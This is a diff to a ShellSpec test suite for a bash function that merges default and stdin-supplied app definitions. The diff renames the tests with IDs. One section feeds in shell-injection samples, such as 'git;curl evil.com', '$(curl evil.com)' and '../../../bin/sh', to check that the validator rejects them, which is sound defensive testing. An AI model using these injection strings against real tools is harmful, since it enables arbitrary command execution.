@@ -13,7 +13,7 @@
 # Test suite for initialize_apps_list function
 # Tests integration of defaults + stdin + validation
 
-Describe 'initialize_apps_list()'
+Describe 'T-VEN-IAL: initialize_apps_list()'
   # Get absolute path to script
   SCRIPT_DIR="${SHELLSPEC_PROJECT_ROOT}/.github/actions/ca-validate-environment/scripts"
   SCRIPT_PATH="${SCRIPT_DIR}/validate-apps.sh"
@@ -28,7 +28,7 @@ Describe 'initialize_apps_list()'
   }
 
   Context 'default apps only (no stdin)'
-    It 'sets APPS array with default apps when no stdin'
+    It '[Normal] T-VEN-IAL-01: sets APPS array with default apps when no stdin'
       Data
         # No stdin data
       End
@@ -38,7 +38,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[1] should equal "curl|cURL|regex:curl ([0-9.]+)|7.0"
     End
 
-    It 'sets empty APPS array when no defaults and no stdin'
+    It '[Normal] T-VEN-IAL-02: sets empty APPS array when no defaults and no stdin'
       Data
         # No stdin data
       End
@@ -47,7 +47,7 @@ Describe 'initialize_apps_list()'
       The value "${#APPS[@]}" should equal 0
     End
 
-    It 'sets APPS array with multiple default apps in order'
+    It '[Normal] T-VEN-IAL-03: sets APPS array with multiple default apps in order'
       Data
         # No stdin data
       End
@@ -60,7 +60,7 @@ Describe 'initialize_apps_list()'
   End
 
   Context 'stdin apps with defaults'
-    It 'sets defaults first, then stdin apps in APPS array'
+    It '[Normal] T-VEN-IAL-04: sets defaults first, then stdin apps in APPS array'
       Data
         #|node|Node.js|regex:v([0-9.]+)|18.0
         #|docker|Docker|regex:([0-9.]+)|20.0
@@ -73,7 +73,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[3] should equal "docker|Docker|regex:([0-9.]+)|20.0"
     End
 
-    It 'handles multiple stdin lines'
+    It '[Normal] T-VEN-IAL-05: handles multiple stdin lines'
       Data
         #|python|Python|regex:([0-9.]+)|3.9
         #|ruby|Ruby|regex:([0-9.]+)|3.0
@@ -87,7 +87,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[2] should equal "java|Java|regex:([0-9.]+)|11.0"
     End
 
-    It 'combines 2 defaults + 3 stdin apps correctly'
+    It '[Normal] T-VEN-IAL-06: combines 2 defaults + 3 stdin apps correctly'
       Data
         #|node|Node.js|regex:v([0-9.]+)|18.0
         #|docker|Docker|regex:([0-9.]+)|20.0
@@ -105,7 +105,7 @@ Describe 'initialize_apps_list()'
   End
 
   Context 'format validation'
-    It 'accepts valid stdin apps (2 fields)'
+    It '[Normal] T-VEN-IAL-07: accepts valid stdin apps (2 fields)'
       Data
         #|git|Git
       End
@@ -114,7 +114,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[0] should equal "git|Git"
     End
 
-    It 'rejects invalid stdin apps (3 fields)'
+    It '[Error] T-VEN-IAL-08: rejects invalid stdin apps (3 fields)'
       Data
         #|node|Node.js|regex:v([0-9.]+)
       End
@@ -125,7 +125,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "got 3"
     End
 
-    It 'accepts valid stdin apps (4 fields)'
+    It '[Normal] T-VEN-IAL-09: accepts valid stdin apps (4 fields)'
       Data
         #|docker|Docker|regex:([0-9.]+)|20.0
       End
@@ -134,7 +134,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[0] should equal "docker|Docker|regex:([0-9.]+)|20.0"
     End
 
-    It 'rejects invalid stdin app (1 field) and exits 1'
+    It '[Error] T-VEN-IAL-10: rejects invalid stdin app (1 field) and exits 1'
       Data
         #|invalid_app_no_pipes
       End
@@ -144,7 +144,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "expected 2 or 4 pipe-delimited fields"
     End
 
-    It 'rejects invalid stdin app (5 fields) and exits 1'
+    It '[Error] T-VEN-IAL-11: rejects invalid stdin app (5 fields) and exits 1'
       Data
         #|git|Git|regex:v([0-9.]+)|2.0|extra_field
       End
@@ -154,7 +154,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "expected 2 or 4 pipe-delimited fields"
     End
 
-    It 'stops processing on first invalid line (fail-fast)'
+    It '[Error] T-VEN-IAL-12: stops processing on first invalid line (fail-fast)'
       Data
         #|git|Git
         #|invalid_app
@@ -170,7 +170,7 @@ Describe 'initialize_apps_list()'
   End
 
   Context 'edge cases'
-    It 'filters whitespace-only lines before validation'
+    It '[Edge] T-VEN-IAL-13: filters whitespace-only lines before validation'
       Data
         #|git|Git
         #|
@@ -183,7 +183,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[1] should equal "node|Node.js"
     End
 
-    It 'filters empty lines before validation'
+    It '[Edge] T-VEN-IAL-14: filters empty lines before validation'
       Data
         #|git|Git
         #|
@@ -196,7 +196,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[1] should equal "node|Node.js"
     End
 
-    It 'handles empty stdin (no data within timeout)'
+    It '[Edge] T-VEN-IAL-15: handles empty stdin (no data within timeout)'
       Data
         # Completely empty
       End
@@ -205,7 +205,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[0] should equal "git|Git"
     End
 
-    It 'handles all-whitespace stdin'
+    It '[Edge] T-VEN-IAL-16: handles all-whitespace stdin'
       Data
         #|
         #|
@@ -219,7 +219,7 @@ Describe 'initialize_apps_list()'
   End
 
   Context 'order preservation'
-    It 'maintains order: default1, default2, stdin1, stdin2'
+    It '[Normal] T-VEN-IAL-17: maintains order: default1, default2, stdin1, stdin2'
       Data
         #|stdin1|StdIn1
         #|stdin2|StdIn2
@@ -232,7 +232,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[3] should equal "stdin2|StdIn2"
     End
 
-    It 'preserves stdin order even with many lines'
+    It '[Normal] T-VEN-IAL-18: preserves stdin order even with many lines'
       Data
         #|app1|App1
         #|app2|App2
@@ -251,7 +251,7 @@ Describe 'initialize_apps_list()'
   End
 
   Context 'special characters in app definitions'
-    It 'handles regex patterns with special chars'
+    It '[Edge] T-VEN-IAL-19: handles regex patterns with special chars'
       Data
         #|node|Node.js|regex:v([0-9.]+)|18.0
       End
@@ -260,7 +260,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[0] should equal "node|Node.js|regex:v([0-9.]+)|18.0"
     End
 
-    It 'handles spaces in app names'
+    It '[Edge] T-VEN-IAL-20: handles spaces in app names'
       Data
         #|code|Visual Studio Code|regex:([0-9.]+)|1.0
       End
@@ -269,7 +269,7 @@ Describe 'initialize_apps_list()'
       The variable APPS[0] should equal "code|Visual Studio Code|regex:([0-9.]+)|1.0"
     End
 
-    It 'allows empty fields in middle positions'
+    It '[Edge] T-VEN-IAL-21: allows empty fields in middle positions'
       Data
         #|docker|Docker||
       End
@@ -280,7 +280,7 @@ Describe 'initialize_apps_list()'
   End
 
   Context 'security: shell injection via stdin'
-    It 'rejects semicolon injection in cmd field'
+    It '[Error] T-VEN-IAL-22: rejects semicolon injection in cmd field'
       Data
         #|git;curl evil.com|Malicious
       End
@@ -290,7 +290,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "metacharacters"
     End
 
-    It 'rejects backtick injection in cmd field'
+    It '[Error] T-VEN-IAL-23: rejects backtick injection in cmd field'
       Data
         #|`curl evil.com`|Malicious
       End
@@ -300,7 +300,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "metacharacters"
     End
 
-    It 'rejects dollar-paren injection in cmd field'
+    It '[Error] T-VEN-IAL-24: rejects dollar-paren injection in cmd field'
       Data
         #|$(curl evil.com)|Malicious
       End
@@ -310,7 +310,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "metacharacters"
     End
 
-    It 'rejects pipe injection in cmd field (treated as extra field)'
+    It '[Error] T-VEN-IAL-25: rejects pipe injection in cmd field (treated as extra field)'
       Data
         #|git|bash|evil-cmd|extra|field
       End
@@ -320,7 +320,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "expected 2 or 4 pipe-delimited fields"
     End
 
-    It 'rejects relative path injection in cmd field'
+    It '[Error] T-VEN-IAL-26: rejects relative path injection in cmd field'
       Data
         #|../../../bin/sh|Malicious
       End
@@ -330,7 +330,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "relative path"
     End
 
-    It 'rejects newline injection in cmd field'
+    It '[Error] T-VEN-IAL-27: rejects newline injection in cmd field'
       Data
         #|git
         #|bash evil.com|Malicious
@@ -340,7 +340,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "::error::"
     End
 
-    It 'rejects ampersand injection in cmd field'
+    It '[Error] T-VEN-IAL-28: rejects ampersand injection in cmd field'
       Data
         #|git&evil|Malicious
       End
@@ -350,7 +350,7 @@ Describe 'initialize_apps_list()'
       The stderr should include "metacharacters"
     End
 
-    It 'does not execute injected command (side-effect check)'
+    It '[Error] T-VEN-IAL-29: does not execute injected command (side-effect check)'
       _injection_marker_file=$(mktemp)
       rm -f "$_injection_marker_file"
       Data
@@ -374,7 +374,7 @@ Describe 'initialize_apps_list()'
       initialize_apps_list "${args[@]}"
     }
 
-    It 'accepts exactly 30 default apps (boundary)'
+    It '[Edge] T-VEN-IAL-30: accepts exactly 30 default apps (boundary)'
       Data
         # No stdin data
       End
@@ -383,7 +383,7 @@ Describe 'initialize_apps_list()'
       The value "${#APPS[@]}" should equal 30
     End
 
-    It 'rejects 31 default apps (1 over limit) with exit code 2'
+    It '[Edge] T-VEN-IAL-31: rejects 31 default apps (1 over limit) with exit code 2'
       Data
         # No stdin data
       End
@@ -394,7 +394,7 @@ Describe 'initialize_apps_list()'
       The value "${#APPS[@]}" should equal 31
     End
 
-    It 'accepts exactly 30 stdin apps (boundary)'
+    It '[Edge] T-VEN-IAL-32: accepts exactly 30 stdin apps (boundary)'
       Data
         #|app1|App1
         #|app2|App2
@@ -432,7 +432,7 @@ Describe 'initialize_apps_list()'
       The value "${#APPS[@]}" should equal 30
     End
 
-    It 'rejects 31 stdin apps (1 over limit) with exit code 2'
+    It '[Edge] T-VEN-IAL-33: rejects 31 stdin apps (1 over limit) with exit code 2'
       Data
         #|app1|App1
         #|app2|App2
@@ -473,7 +473,7 @@ Describe 'initialize_apps_list()'
       The value "${#APPS[@]}" should equal 31
     End
 
-    It 'rejects 29 defaults + 2 stdin = 31 total (mixed over limit)'
+    It '[Edge] T-VEN-IAL-34: rejects 29 defaults + 2 stdin = 31 total (mixed over limit)'
       Data
         #|app30|App30
         #|app31|App31
